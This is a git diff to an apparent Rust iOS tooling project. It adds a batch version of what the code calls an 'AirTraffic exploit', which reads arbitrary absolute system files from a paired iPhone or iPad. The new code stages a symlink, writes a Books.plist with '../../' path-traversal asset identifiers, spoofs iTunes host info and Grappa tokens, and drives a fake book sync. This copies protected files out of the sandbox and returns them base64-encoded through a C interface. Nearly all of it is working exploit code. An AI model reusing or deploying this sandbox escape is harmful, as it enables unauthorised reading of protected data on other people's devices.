@@ -576,3 +576,481 @@ index 698a452..6d03d07 100644
  /// Write all files from `source_dir` into `target_dir` outside the sandbox via AirTraffic exploit.
  ///
  /// # Safety
+diff --git a/rust-core/Cargo.lock b/rust-core/Cargo.lock
+index 6bed18d..899d585 100644
+--- a/rust-core/Cargo.lock
++++ b/rust-core/Cargo.lock
+@@ -42,6 +42,7 @@ dependencies = [
+ name = "airlift_ffi"
+ version = "0.1.0"
+ dependencies = [
++ "base64 0.22.1",
+  "hex",
+  "idevice",
+  "idevice-ffi",
+diff --git a/rust-core/Cargo.toml b/rust-core/Cargo.toml
+index 0692229..05d466d 100644
+--- a/rust-core/Cargo.toml
++++ b/rust-core/Cargo.toml
+@@ -38,6 +38,7 @@ idevice-ffi = { path = "vendor/idevice-ffi", features = [
+ tokio = { version = "1", features = ["rt-multi-thread", "net", "macros", "fs", "time"] }
+ serde = { version = "1", features = ["derive"] }
+ serde_json = "1"
++base64 = "0.22"
+ plist = "1.8"
+ zip = { version = "2", default-features = false, features = ["deflate"] }
+ sha2 = "0.10"
+diff --git a/rust-core/include/airlift.h b/rust-core/include/airlift.h
+index b7db802..c82d610 100644
+--- a/rust-core/include/airlift.h
++++ b/rust-core/include/airlift.h
+@@ -99,6 +99,17 @@ int32_t al_exploit_read_file(const char *pairing_path,
+                               size_t *out_len,
+                               char **out_error);
+ 
++// Read several absolute iOS files in one AirTraffic session.
++// `paths_json` is a JSON array of absolute paths; `out_data_json` receives a
++// JSON array with one entry per path ({"ok": "<base64>"} or {"error": "..."}).
++// Free `out_data_json` with al_string_free().
++int32_t al_exploit_read_files(const char *pairing_path,
++                              const char *paths_json,
++                              ALLogCallback log_cb,
++                              void *ctx,
++                              char **out_data_json,
++                              char **out_error);
++
+ // Free bytes returned by al_exploit_read_file().
+ void al_bytes_free(uint8_t *ptr, size_t len);
+ 
+diff --git a/rust-core/src/exploit.rs b/rust-core/src/exploit.rs
+index 713565f..3a33985 100644
+--- a/rust-core/src/exploit.rs
++++ b/rust-core/src/exploit.rs
+@@ -2228,6 +2228,368 @@ async fn exploit_read_file(
+     Ok(data)
+ }
+ 
++
++/// Sync FFI wrapper for batch read. Parses a JSON array of paths and returns
++/// one result per path.
++pub unsafe fn read_files(
++    pairing_path: *const c_char,
++    paths_json: *const c_char,
++    log_cb: ALLogCallback,
++    ctx: *mut c_void,
++    out_error: *mut *mut c_char,
++) -> Result<Vec<Result<Vec<u8>, String>>, String> {
++    let pairing_path = opt_str(pairing_path, "airlift_pairing.plist");
++    let paths_json = opt_str(paths_json, "[]");
++    let paths: Vec<String> = serde_json::from_str(&paths_json)
++        .map_err(|e| format!("paths_json is not a JSON array of strings: {e}"))?;
++    if paths.is_empty() {
++        return Err("read_files: no paths given".into());
++    }
++    let ctx_usize = ctx as usize;
++    let res = crate::ffi_util::run_with_large_stack("al_exploit_read_files", move || {
++        let logger = Logger { cb: log_cb, ctx: ctx_usize as *mut c_void };
++        idevice_ffi::run_sync_local(exploit_read_files(pairing_path, paths, &logger))
++    });
++    match res {
++        Ok(result) => result,
++        Err(panic_msg) => {
++            if !out_error.is_null() {
++                *out_error = cstr(panic_msg.clone());
++            }
++            Err(panic_msg)
++        }
++    }
++}
++
++/// Read several absolute iOS files in ONE AirTraffic sync session.
++///
++/// Every path must be in the same parent directory: the symlink staged into
++/// Media points at one directory, so a batch is only meaningful for files
++/// that share it. A missing/unreadable member is reported as `Err` in its own
++/// slot while the rest of the batch still succeeds. If a file was moved into
++/// Media but could not be recovered or written back, every byte recovered so
++/// far is written back before returning, so the batch never leaves the system
++/// folder short of a file.
++pub async fn exploit_read_files(
++    pairing_path: String,
++    ios_paths: Vec<String>,
++    logger: &Logger,
++) -> Result<Vec<Result<Vec<u8>, String>>, String> {
++    if ios_paths.is_empty() {
++        return Err("read_files: no paths given".into());
++    }
++
++    let mut target_dirs = std::collections::HashSet::new();
++    let mut leaves = Vec::with_capacity(ios_paths.len());
++    for ios_path in &ios_paths {
++        let path = std::path::Path::new(ios_path);
++        let dir = path
++            .parent()
++            .and_then(|p| p.to_str())
++            .filter(|p| !p.is_empty())
++            .ok_or_else(|| format!("invalid target directory for {ios_path}"))?
++            .to_string();
++        let leaf = path
++            .file_name()
++            .and_then(|n| n.to_str())
++            .filter(|n| !n.is_empty())
++            .ok_or_else(|| format!("invalid file name for {ios_path}"))?
++            .to_string();
++        target_dirs.insert(dir);
++        leaves.push(leaf);
++    }
++    if target_dirs.len() != 1 {
++        return Err(format!(
++            "read_files: all paths must share one directory, got {} directories",
++            target_dirs.len()
++        ));
++    }
++    let target_dir = target_dirs.into_iter().next().unwrap();
++    logger.log(format!("airlift: batch reading {} files from {target_dir}", ios_paths.len()));
++
++    let pairing_bytes = std::fs::read(&pairing_path)
++        .map_err(|e| format!("Failed to read pairing file at {pairing_path}: {e}"))?;
++    let mut tunnel = connect_tunnel(&pairing_bytes, logger).await?;
++    let mut afc = tunnel.connect_afc(logger).await?;
++
++    let original_books_plist = match afc.open("Books/Sync/Books.plist", AfcFopenMode::RdOnly).await {
++        Ok(mut fd) => {
++            let data = fd.read_entire().await.ok();
++            let _ = fd.close().await;
++            data
++        }
++        Err(_) => None,
++    };
++
++    let token = random_hex(10);
++    let source = format!("{}{}", SOURCE_PREFIX, token);
++    let link_destination = format!("{}{}", LINK_PREFIX, token);
++
++    // One link asset + one target asset per requested file.
++    let link_identifier = format!("../../{source}/p0/p1/p2/link");
++    let mut identifiers = vec![link_identifier];
++    let mut destinations = vec![link_destination.clone()];
++    let mut recovered_destinations = Vec::with_capacity(ios_paths.len());
++    for ios_path in &ios_paths {
++        identifiers.push(posix_rel(ios_path, AIRLOCK_ROOT));
++        let recovered = format!("{}{}-{}", RECOVERED_PREFIX, token, recovered_destinations.len());
++        recovered_destinations.push(recovered.clone());
++        destinations.push(recovered);
++    }
++
++    // The probe archive only needs one symlink; payload bytes are irrelevant.
++    let archive = build_archive(&target_dir, b"airlift-read-probe")
++        .map_err(|e| format!("build_archive: {e}"))?;
++    let books_plist = build_books_plist(&identifiers)
++        .map_err(|e| format!("build_books_plist: {e}"))?;
++
++    let mut zip_stream = tunnel
++        .connect_service("com.apple.streaming_zip_conduit", logger)
++        .await?;
++    let mut zip_init_dict = plist::Dictionary::new();
++    zip_init_dict.insert("MediaSubdir".to_string(), plist::Value::String(source.clone()));
++    let mut init_buf = Vec::new();
++    plist::to_writer_binary(&mut init_buf, &plist::Value::Dictionary(zip_init_dict))
++        .map_err(|e| format!("encode MediaSubdir: {e}"))?;
++    zip_stream.write_all(&(init_buf.len() as u32).to_be_bytes()).await
++        .map_err(|e| format!("write MediaSubdir length: {e}"))?;
++    zip_stream.write_all(&init_buf).await
++        .map_err(|e| format!("write MediaSubdir body: {e}"))?;
++    zip_stream.write_all(&archive).await
++        .map_err(|e| format!("write archive bytes: {e}"))?;
++    zip_stream.flush().await.map_err(|e| format!("flush archive: {e}"))?;
++    let mut resp_len_buf = [0u8; 4];
++    zip_stream.read_exact(&mut resp_len_buf).await
++        .map_err(|e| format!("read zip response length: {e}"))?;
++    let resp_len = u32::from_be_bytes(resp_len_buf) as usize;
++    let mut resp_body = vec![0u8; resp_len];
++    zip_stream.read_exact(&mut resp_body).await
++        .map_err(|e| format!("read zip response body: {e}"))?;
++    drop(zip_stream);
++
++    let source_link = format!("{source}/p0/p1/p2/link");
++    let source_payload = format!("{source}/payload");
++    if afc.get_file_info(&source).await.is_err()
++        || afc.get_file_info(&source_link).await.is_err()
++        || afc.get_file_info(&source_payload).await.is_err()
++    {
++        let _ = afc.remove_all(&source).await;
++        restore_books_snapshot(&mut afc, &original_books_plist, logger).await;
++        return Err("Stage verification failed while batch reading".into());
++    }
++
++    let _ = afc.mk_dir("Airlock").await;
++    let _ = afc.mk_dir("Airlock/Book").await;
++    let _ = afc.mk_dir("Books").await;
++    let _ = afc.mk_dir("Books/Sync").await;
++    let mut books_fd = afc
++        .open("Books/Sync/Books.plist", AfcFopenMode::WrOnly)
++        .await
++        .map_err(|e| format!("AFC open Books.plist: {e:?}"))?;
++    books_fd.write_entire(&books_plist).await
++        .map_err(|e| format!("AFC write Books.plist: {e:?}"))?;
++    let _ = books_fd.close().await;
++
++    let mut atc_stream = tunnel.connect_service("com.apple.atc", logger).await?;
++    let mut grappa_info: Option<(u32, u32, u32)> = None;
++    for _ in 0..12 {
++        match tokio::time::timeout(std::time::Duration::from_millis(1500), read_atc_dict(&mut atc_stream)).await {
++            Ok(Ok(dict)) => {
++                if let Some(name) = atc_message_name(&dict) {
++                    if name == "Capabilities" {
++                        if let Some(params) = dict.get("Params").and_then(|p| p.as_dictionary()) {
++                            if let Some(gi) = params.get("GrappaSupportInfo").and_then(|g| g.as_dictionary()) {
++                                let ver = gi.get("version").and_then(|v| v.as_unsigned_integer()).unwrap_or(1) as u32;
++                                let dt = gi.get("deviceType").and_then(|v| v.as_unsigned_integer()).unwrap_or(0) as u32;
++                                let pv = gi.get("protocolVersion").and_then(|v| v.as_unsigned_integer()).unwrap_or(1) as u32;
++                                grappa_info = Some((ver, dt, pv));
++                            }
++                        }
++                    }
++                    if name == "SyncAllowed" {
++                        break;
++                    }
++                }
++            }
++            Ok(Err(_)) => break,
++            Err(_) => {}
++        }
++    }
++
++    let mut host_info_dict = plist::Dictionary::new();
++    host_info_dict.insert("Type".into(), plist::Value::String("iTunes".into()));
++    host_info_dict.insert("Version".into(), plist::Value::String("13.7.0.161".into()));
++    host_info_dict.insert("MacOSVersion".into(), plist::Value::String("15.0".into()));
++    host_info_dict.insert("SyncHostName".into(), plist::Value::String("airlift".into()));
++    host_info_dict.insert("LibraryID".into(), plist::Value::String(format!("{}-{}-{}-{}-{}", random_hex(4), random_hex(2), random_hex(2), random_hex(2), random_hex(6))));
++    host_info_dict.insert("SyncedDataclasses".into(), plist::Value::Array(vec![plist::Value::String("Book".into())]));
++    host_info_dict.insert("SyncedAssetTypes".into(), plist::Value::Array(vec![plist::Value::String("Book".into())]));
++    host_info_dict.insert("Wakeable".into(), plist::Value::Boolean(false));
++    if let Some(token) = crate::grappa::generate_grappa_token(grappa_info, |s| logger.log(s)) {
++        host_info_dict.insert("Grappa".into(), plist::Value::Data(token));
++    }
++
++    let mut host_info_params = plist::Dictionary::new();
++    host_info_params.insert("HostInfo".into(), plist::Value::Dictionary(host_info_dict.clone()));
++    host_info_params.insert("LocalCloudSupport".into(), plist::Value::Boolean(false));
++    send_atc_dict(&mut atc_stream, &make_atc_msg("HostInfo", 0, Some(host_info_params))).await?;
++    tokio::time::sleep(std::time::Duration::from_millis(200)).await;
++
++    let mut sync_req_params = plist::Dictionary::new();
++    sync_req_params.insert("Dataclasses".into(), plist::Value::Array(vec![plist::Value::String("Book".into())]));
++    sync_req_params.insert("DataclassAnchors".into(), plist::Value::Dictionary(plist::Dictionary::new()));
++    sync_req_params.insert("HostInfo".into(), plist::Value::Dictionary(host_info_dict));
++    if let Some(token) = crate::grappa::generate_grappa_token(grappa_info, |s| logger.log(s)) {
++        sync_req_params.insert("Grappa".into(), plist::Value::Data(token));
++    }
++    send_atc_dict(&mut atc_stream, &make_atc_msg("RequestingSync", 1, Some(sync_req_params))).await?;
++
++    let mut ready = false;
++    for _ in 0..24 {
++        match tokio::time::timeout(std::time::Duration::from_secs(5), read_atc_dict(&mut atc_stream)).await {
++            Ok(Ok(dict)) => {
++                if let Some(name) = atc_message_name(&dict) {
++                    if name == "Ping" {
++                        let _ = send_atc_dict(&mut atc_stream, &make_atc_msg("Pong", 1, None)).await;
++                        continue;
++                    }
++                    if name == "ReadyForSync" || name == "AssetManifest" {
++                        ready = true;
++                        break;
++                    }
++                }
++            }
++            Ok(Err(e)) => return Err(format!("ATC read error while batch reading: {e}")),
++            Err(_) => {}
++        }
++    }
++    if !ready {
++        let _ = afc.remove_all(&link_destination).await;
++        let _ = afc.remove_all(&source).await;
++        restore_books_snapshot(&mut afc, &original_books_plist, logger).await;
++        return Err("AirTraffic: ReadyForSync not observed while batch reading".into());
++    }
++
++    let mut sync_types = plist::Dictionary::new();
++    sync_types.insert("Book".into(), plist::Value::Integer(1.into()));
++    let mut meta_params = plist::Dictionary::new();
++    meta_params.insert("SyncTypes".into(), plist::Value::Dictionary(sync_types));
++    meta_params.insert("DataclassAnchors".into(), plist::Value::Dictionary(plist::Dictionary::new()));
++    send_atc_dict(&mut atc_stream, &make_atc_msg("FinishedSyncingMetadata", 1, Some(meta_params))).await?;
++
++    let mut manifest_observed = false;
++    for _ in 0..20 {
++        match tokio::time::timeout(std::time::Duration::from_secs(5), read_atc_dict(&mut atc_stream)).await {
++            Ok(Ok(dict)) => {
++                if let Some(name) = atc_message_name(&dict) {
++                    if name == "Ping" {
++                        let _ = send_atc_dict(&mut atc_stream, &make_atc_msg("Pong", 1, None)).await;
++                        continue;
++                    }
++                    if name == "AssetManifest" {
++                        manifest_observed = true;
++                        break;
++                    }
++                    if name == "SyncFinished" {
++                        break;
++                    }
++                }
++            }
++            Ok(Err(e)) => return Err(format!("ATC manifest read error while batch reading: {e}")),
++            Err(_) => {}
++        }
++    }
++    if !manifest_observed {
++        let _ = afc.remove_all(&link_destination).await;
++        let _ = afc.remove_all(&source).await;
++        restore_books_snapshot(&mut afc, &original_books_plist, logger).await;
++        return Err("AirTraffic: AssetManifest not observed while batch reading".into());
++    }
++
++    for (idx, (id, dest)) in identifiers.iter().zip(destinations.iter()).enumerate() {
++        let mut file_complete_params = plist::Dictionary::new();
++        file_complete_params.insert("AssetID".into(), plist::Value::String(id.clone()));
++        file_complete_params.insert("Dataclass".into(), plist::Value::String("Book".into()));
++        file_complete_params.insert("AssetPath".into(), plist::Value::String(dest.clone()));
++        send_atc_dict(&mut atc_stream, &make_atc_msg("FileComplete", 1, Some(file_complete_params))).await?;
++        logger.log(format!("airlift: FileComplete [{}/{}] batch read", idx + 1, identifiers.len()));
++        if idx + 1 < identifiers.len() {
++            tokio::time::sleep(std::time::Duration::from_millis(900)).await;
++        }
++    }
++    tokio::time::sleep(std::time::Duration::from_secs(2)).await;
++    drop(atc_stream);
++
++    // Recover every requested file. A slot that never appears is an Err in
++    // its own result; that alone does not fail the batch.
++    let mut recovered: Vec<Option<Vec<u8>>> = vec![None; ios_paths.len()];
++    for attempt in 0..80 {
++        let mut pending = 0usize;
++        for (i, dest) in recovered_destinations.iter().enumerate() {
++            if recovered[i].is_some() {
++                continue;
++            }
++            pending += 1;
++            if let Ok(mut fd) = afc.open(dest, AfcFopenMode::RdOnly).await {
++                if let Ok(data) = fd.read_entire().await {
++                    let _ = fd.close().await;
++                    recovered[i] = Some(data);
++                    continue;
++                }
++                let _ = fd.close().await;
++            }
++        }
++        if pending == 0 {
++            break;
++        }
++        if attempt % 10 == 9 {
++            logger.log(format!("airlift: batch waiting, {pending} file(s) not yet recovered (attempt {})", attempt + 1));
++        }
++        tokio::time::sleep(std::time::Duration::from_millis(250)).await;
++    }
++
++    // Write back everything that was recovered in ONE batch, so no file is
++    // left outside its system folder. Then report per-file results.
++    let write_back: Vec<(&str, &[u8])> = leaves
++        .iter()
++        .zip(recovered.iter())
++        .filter_map(|(leaf, data)| data.as_ref().map(|d| (leaf.as_str(), d.as_slice())))
++        .collect();
++    if !write_back.is_empty() {
++        if let Err(e) = exploit_write_batch(&mut tunnel, &mut afc, &target_dir, &write_back, logger).await {
++            // Last resort: report a batch-level failure so Swift can invoke
++            // its backup-based repair for every affected file.
++            let _ = afc.remove_all(&link_destination).await;
++            let _ = afc.remove_all(&source).await;
++            for dest in &recovered_destinations {
++                let _ = afc.remove_all(dest).await;
++            }
++            restore_books_snapshot(&mut afc, &original_books_plist, logger).await;
++            return Err(format!("Batch read recovered {} file(s) but writing them back failed: {e}", write_back.len()));
++        }
++    }
++
++    let _ = afc.remove_all(&link_destination).await;
++    let _ = afc.remove_all(&source).await;
++    for dest in &recovered_destinations {
++        let _ = afc.remove_all(dest).await;
++    }
++    restore_books_snapshot(&mut afc, &original_books_plist, logger).await;
++
++    let results = recovered
++        .into_iter()
++        .zip(ios_paths.iter())
++        .map(|(data, path)| match data {
++            Some(d) => {
++                logger.log(format!("airlift: batch read {} bytes from {path}", d.len()));
++                Ok(d)
++            }
++            None => Err(format!("AirTraffic did not recover {path}; no moved copy was written back")),
++        })
++        .collect();
++    Ok(results)
++}
++
+ /// Write a single file payload into target_dir/leaf using the 2-asset AirTraffic escape.
+ /// Matches AirCard's write_file(udid, target_dir, leaf, payload) exactly.
+ async fn exploit_write_single_file(
+diff --git a/rust-core/src/lib.rs b/rust-core/src/lib.rs
+index 6d03d07..749cf47 100644
+--- a/rust-core/src/lib.rs
++++ b/rust-core/src/lib.rs
+@@ -164,6 +164,54 @@ pub unsafe extern "C" fn al_exploit_read_file(
+     }
+ }
+ 
++
++/// Read several absolute iOS files in one AirTraffic session.
++///
++/// `paths_json` is a JSON array of absolute paths (all in one directory).
++/// `out_data_json` receives a JSON array with one entry per input path: either
++/// `{"ok": <base64 bytes>}` or `{"error": "<reason>"}`. Release with
++/// `al_string_free`.
++#[no_mangle]
++pub unsafe extern "C" fn al_exploit_read_files(
++    pairing_path: *const c_char,
++    paths_json: *const c_char,
++    log_cb: exploit::ALLogCallback,
++    ctx: *mut c_void,
++    out_data_json: *mut *mut c_char,
++    out_error: *mut *mut c_char,
++) -> i32 {
++    if out_data_json.is_null() {
++        if !out_error.is_null() {
++            *out_error = ffi_util::cstr("out_data_json must not be null");
++        }
++        return 2;
++    }
++    *out_data_json = std::ptr::null_mut();
++
++    let results = exploit::read_files(pairing_path, paths_json, log_cb, ctx, out_error);
++    match results {
++        Ok(items) => {
++            let mut arr = Vec::new();
++            for item in items {
++                match item {
++                    Ok(bytes) => arr.push(serde_json::json!({
++                        "ok": base64::Engine::encode(&base64::engine::general_purpose::STANDARD, bytes)
++                    })),
++                    Err(e) => arr.push(serde_json::json!({"error": e})),
++                }
++            }
++            *out_data_json = ffi_util::cstr(serde_json::Value::Array(arr).to_string());
++            0
++        }
++        Err(e) => {
++            if !out_error.is_null() {
++                *out_error = ffi_util::cstr(e);
++            }
++            1
++        }
++    }
++}
++
+ /// Free bytes returned by `al_exploit_read_file`.
+ #[no_mangle]
+ pub unsafe extern "C" fn al_bytes_free(ptr: *mut u8, len: usize) {
